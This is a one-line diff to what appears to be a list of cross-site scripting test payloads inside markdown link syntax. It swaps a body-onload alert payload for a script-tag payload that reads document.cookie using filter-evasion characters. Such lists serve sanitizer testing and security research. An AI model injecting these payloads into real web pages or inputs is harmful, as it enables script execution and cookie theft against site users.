@@ -1,1 +1,1 @@
-[XSS](<BODY ONLOAD=alert(’XSS’)>)
+[XSS](“><<script>alert(document.cookie);//<</script>)
